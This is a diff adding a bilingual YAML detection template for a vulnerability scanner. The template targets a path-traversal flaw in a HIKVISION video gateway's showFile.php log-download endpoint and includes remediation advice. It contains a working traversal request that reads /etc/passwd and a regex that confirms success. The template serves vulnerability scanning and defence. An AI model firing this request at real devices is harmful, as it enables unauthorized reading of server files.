@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0486
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /serverLog/showFile.php?fileName=../../../../../etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以路径穿越参数读取 /etc/passwd，验证日志下载接口是否过滤文件名
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: 'root:[x*]?:0:0:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: HIKVISION
+Lang:
+  - php
+Tech:
+  - hikvision
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HIKVISION 视频编码设备接入网关 showFile.php 任意文件下载
+    Description: |-
+      海康威视视频编码设备接入网关的 /serverLog/showFile.php 日志下载接口未过滤 fileName 参数，
+      可携带 ../ 路径穿越读取服务器任意文件（源码中直接 fopen('../../../log/'.$file_name)）。
+      （**文件内容判定**）：GET /serverLog/showFile.php?fileName=../../../../../etc/passwd 的响应
+      命中 root:x:0:0:（passwd 根账号行）即判定任意文件下载成立。
+      已知边界：接口仅存在于带 showFile.php 的网关/日志组件版本；PHP open_basedir 限制或响应编码差异
+      可能漏报；读取的为只读系统文件，无变更行为。
+    Solution: 升级到官方修复版本；showFile.php 对 fileName 做白名单（仅允许日志目录内文件）；限制该接口仅内网/管理端可达。
+    AffectedProducts: HIKVISION 视频编码设备接入网关
+  en:
+    Name: HIKVISION Video Coding Device Gateway showFile.php Arbitrary File Download
+    Description: |-
+      The /serverLog/showFile.php log-download endpoint of the HIKVISION video coding device
+      gateway does not filter the fileName parameter, allowing ../ path traversal to read arbitrary server files
+      (the source directly fopen('../../../log/'.$file_name)).
+      Judgment basis (**file content judgment**): a GET with fileName=../../../../../etc/passwd whose response
+      contains root:x:0:0: (the passwd root line) confirms arbitrary file download.
+      Known limitations: the endpoint only exists in gateway/log components shipping showFile.php; PHP
+      open_basedir restrictions or response encoding differences may cause misses; read-only system file, no
+      mutation.
+    Solution: Upgrade to the official fixed version; whitelist fileName in showFile.php (log directory only); restrict the endpoint to intranet/management access.
+    AffectedProducts: HIKVISION Video Coding Device Access Gateway
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
